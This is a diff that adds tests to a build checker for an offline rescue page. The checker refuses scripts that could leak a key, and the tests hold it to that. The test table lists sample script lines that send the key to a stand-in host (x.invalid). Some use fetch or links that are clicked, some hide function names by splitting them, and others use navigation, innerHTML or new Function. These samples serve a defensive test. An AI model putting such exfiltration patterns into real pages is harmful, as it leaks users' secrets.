@@ -235,6 +235,113 @@ describe("the offline rescue page's build (B5 stage 2, D68)", () => {
         expect(fs.existsSync(target)).toEqual(false);
     });
 
+    // The second reviewer's finding F (L3): the policy stops requests but
+    // not a page that makes
+    // a link holding the key and clicks it, and the old search missed it
+    // when a name was written in pieces. Each is built as a page of its own
+    // and must stop the build with nothing written.
+    test.each([
+        ["a plain fetch", 'fetch("https://x.invalid/?k=" + key);', "fetch"],
+        [
+            "a fetch whose name is written in pieces",
+            'globalThis["fe" + "tch"]("https://x.invalid/?k=" + key);',
+            "a name looked up on the global object",
+        ],
+        [
+            "a link with the key in its address, clicked",
+            'const a = document.createElement("a");\na.href = "data:text/plain," + key;\ndocument.body.append(a);\na.click();',
+            "createElement",
+        ],
+        [
+            "a link clicked without createElement",
+            'const a = document.body.firstElementChild;\na.setAttribute("href", "https://x.invalid/?k=" + key);\na.click();',
+            "setAttribute with a name other than aria-*",
+        ],
+        [
+            "a link clicked, found by its attribute",
+            'document.querySelector("a").click();',
+            "a click",
+        ],
+        ["an address set on href", "a.href = key;", "href"],
+        ["the navigation api", "navigation.navigate(key);", "navigation"],
+        ["markup from text", "document.body.innerHTML = key;", "markup"],
+        ["code from text", "new Function(key)();", "code made from text"],
+        [
+            "a computed name on window",
+            'window["op" + "en"](key);',
+            "a name looked up on the global object",
+        ],
+        [
+            "a computed name on self, optional",
+            'self?.["lo" + "cation"] = key;',
+            "a name looked up on the global object",
+        ],
+        ["location", "location = key;", "location"],
+        ["window.open", "window.open(key);", "window.open"],
+    ])("refuses a script with %s, and writes nothing", (name, code, why) => {
+        const target = path.join(folder, `${name}.html`);
+        const done = run(
+            "--from",
+            makeBuild(`bypass ${name}`, {
+                "rescue.html": page,
+                "assets/rescue-1a2b3c.js": `${program}${code}\n`,
+            }),
+            target,
+        );
+        expect(done.code).toEqual(1);
+        expect(done.said).toContain("NOT a rescue page that stands alone");
+        expect(done.said).toContain(why);
+        expect(fs.existsSync(target)).toEqual(false);
+    });
+
+    test("allows the aria-current mark the page puts on its steps", () => {
+        const target = path.join(folder, "aria.html");
+        const done = run(
+            "--from",
+            makeBuild("aria", {
+                "rescue.html": page,
+                "assets/rescue-1a2b3c.js": `${program}const p = {};\np.setAttribute("aria-current", "step");\np.removeAttribute("aria-current");\n`,
+            }),
+            target,
+        );
+        expect(done.said).not.toContain("NOT a rescue page");
+        expect(done.code).toEqual(0);
+    });
+
+    test("says what the check is and is not, and prints the file's sha256", () => {
+        const said = run("--check", out).said;
+        expect(said).toMatch(/makes no requests/);
+        expect(said).toMatch(/no navigation code/);
+        expect(said).toMatch(/offline/);
+        expect(said).toMatch(/sha256 of the file: [0-9a-f]{64}/);
+        expect(said).not.toMatch(/cannot send/i);
+    });
+
+    // The real page, built by vite from the real source, passes the same check
+    test("the page built from the real source passes", () => {
+        const into = path.join(folder, "real-build");
+        const vite = child.spawnSync(
+            nodePath,
+            [
+                path.join(root, "node_modules", "vite", "bin", "vite.js"),
+                "build",
+                "--config",
+                "vite.rescue.config.mjs",
+                "--outDir",
+                into,
+            ],
+            { cwd: root, encoding: "utf8" },
+        );
+        expect(vite.status).toEqual(0);
+
+        const target = path.join(folder, "real.html");
+        const done = run("--from", into, target);
+        expect(done.said).not.toContain("NOT a rescue page");
+        expect(done.code).toEqual(0);
+        expect(done.said).toMatch(/sha256 of the file: [0-9a-f]{64}/);
+        expect(fs.existsSync(target)).toEqual(true);
+    }, 120_000);
+
     test("refuses a build whose script asks the network, and writes nothing", () => {
         const target = path.join(folder, "asks.html");
         const done = run(
